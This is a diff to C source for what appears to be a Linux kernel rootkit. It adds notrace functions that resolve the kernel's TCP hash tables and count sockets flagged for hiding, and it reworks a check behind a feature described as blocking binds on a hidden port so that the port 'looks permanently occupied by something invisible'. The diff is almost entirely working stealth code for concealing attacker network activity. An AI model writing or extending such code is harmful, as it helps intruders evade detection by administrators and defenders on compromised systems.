@@ -925,7 +925,62 @@ static notrace int hooked_ctnetlink_dump_table(struct sk_buff *skb,
 /* v6.2x (critic finding): "blocks new binds on hidden port" was claimed
  * but never implemented. Do it for real: deny bind() on the hidden port
  * so the port looks permanently occupied by something invisible. */
-static struct inet_hashinfo *nch_inet_hashinfo;
+ static struct inet_hashinfo *nch_inet_hashinfo;
+
+static notrace struct inet_hashinfo *nch_get_tcp_hashinfo(void)
+{
+    if (!nch_inet_hashinfo) {
+        nch_inet_hashinfo = (struct inet_hashinfo *)
+            resolve_sym("tcp_hashinfo");
+        if (!nch_inet_hashinfo)
+            nch_inet_hashinfo = (struct inet_hashinfo *)
+                resolve_sym("inet_hashinfo");
+    }
+    return nch_inet_hashinfo;
+}
+
+notrace int nch_hidden_tcp_sock_count(void)
+{
+    struct inet_hashinfo *h = nch_get_tcp_hashinfo();
+    int hidden = 0;
+    unsigned int i;
+
+    if (!h)
+        return 0;
+    rcu_read_lock();
+    if (h->ehash) {
+        for (i = 0; i <= h->ehash_mask; i++) {
+            struct sock *sk;
+            struct hlist_nulls_node *node;
+            sk_nulls_for_each_rcu(sk, node, &h->ehash[i].chain) {
+                if (should_hide_sock(sk))
+                    hidden++;
+            }
+        }
+    }
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(4,5,0)
+    if (h->lhash2) {
+        for (i = 0; i <= h->lhash2_mask; i++) {
+            struct sock *sk;
+            struct hlist_nulls_node *node;
+            sk_nulls_for_each_rcu(sk, node, &h->lhash2[i].nulls_head) {
+                if (should_hide_sock(sk))
+                    hidden++;
+            }
+        }
+    }
+#else
+    for (i = 0; i < INET_LHTABLE_SIZE; i++) {
+        struct sock *sk;
+        sk_for_each_rcu(sk, &h->listening_hash[i].head) {
+            if (should_hide_sock(sk))
+                hidden++;
+        }
+    }
+#endif
+    rcu_read_unlock();
+    return hidden;
+}
 
 static notrace bool nch_port_in_use(unsigned short port)
 {
@@ -934,8 +989,7 @@ static notrace bool nch_port_in_use(unsigned short port)
     int i;
 
     if (!nch_inet_hashinfo)
-        nch_inet_hashinfo = (struct inet_hashinfo *)
-            resolve_sym("inet_hashinfo");
+        nch_inet_hashinfo = nch_get_tcp_hashinfo();
     if (!nch_inet_hashinfo || !nch_inet_hashinfo->bhash)
         return false; /* can't verify — don't block */
 
